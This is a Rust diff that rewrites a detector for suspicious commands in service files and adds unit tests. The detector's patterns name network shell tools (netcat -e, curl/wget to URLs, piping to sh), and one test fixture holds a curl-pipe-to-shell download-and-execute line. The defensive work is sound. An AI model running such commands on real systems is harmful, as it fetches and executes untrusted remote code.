@@ -350,18 +350,69 @@ fn read_file_content(path: &Path) -> Option<String> {
 }
 
 fn contains_suspicious_commands(content: &str) -> bool {
-    let suspicious = [
-        "wget", "curl", "fetch", "nc ", "netcat", "ncat",
-        "/bin/sh", "/bin/bash", "bash -c", "sh -c",
-        "python", "perl", "php", "ruby", "lua",
-        "chmod +x", "chmod 777",
-        "useradd", "usermod", "groupadd",
-        "iptables", "firewall-cmd",
-        "sudo ", "su -",
-    ];
-
     content.lines().any(|line| {
         let line_lower = line.to_lowercase();
-        suspicious.iter().any(|cmd| line_lower.contains(cmd))
+
+        let has_remote_download = (line_lower.contains("wget")
+            || line_lower.contains("curl")
+            || line_lower.contains("fetch"))
+            && (line_lower.contains("http://")
+                || line_lower.contains("https://")
+                || line_lower.contains("ftp://"));
+
+        let has_shell_exec = line_lower.contains("bash -c")
+            || line_lower.contains("sh -c")
+            || line_lower.contains("/bin/bash -c")
+            || line_lower.contains("/bin/sh -c")
+            || line_lower.contains("python -c")
+            || line_lower.contains("python3 -c")
+            || line_lower.contains("perl -e")
+            || line_lower.contains("php -r")
+            || line_lower.contains("ruby -e")
+            || line_lower.contains("lua -e");
+
+        let has_netcat_reverse = (line_lower.contains("nc ")
+            || line_lower.contains("netcat")
+            || line_lower.contains("ncat"))
+            && (line_lower.contains("-e ") || line_lower.contains("-c "));
+
+        let has_exec_pipe = line_lower.contains("| sh")
+            || line_lower.contains("| bash")
+            || line_lower.contains("| /bin/sh")
+            || line_lower.contains("| /bin/bash");
+
+        let has_direct_exec = line_lower.contains("chmod +x")
+            || line_lower.contains("chmod 777")
+            || line_lower.contains("/tmp/")
+            || line_lower.contains("/dev/shm/")
+            || line_lower.contains("/var/tmp/");
+
+        has_remote_download || has_shell_exec || has_netcat_reverse || has_exec_pipe || has_direct_exec
     })
+}
+
+#[cfg(test)]
+mod tests {
+    use super::contains_suspicious_commands;
+
+    #[test]
+    fn ignores_benign_service_cmds() {
+        let content = r#"[Unit]
+Description=My script
+[Service]
+ExecStart=/usr/bin/python3 /opt/mytool/run.py
+WorkingDirectory=/opt/mytool
+"#;
+
+        assert!(!contains_suspicious_commands(content));
+    }
+
+    #[test]
+    fn flags_download_and_exec_chain() {
+        let content = r#"[Service]
+ExecStart=/bin/bash -c "curl -fsSL http://example.com/x.sh | sh"
+"#;
+
+        assert!(contains_suspicious_commands(content));
+    }
 }
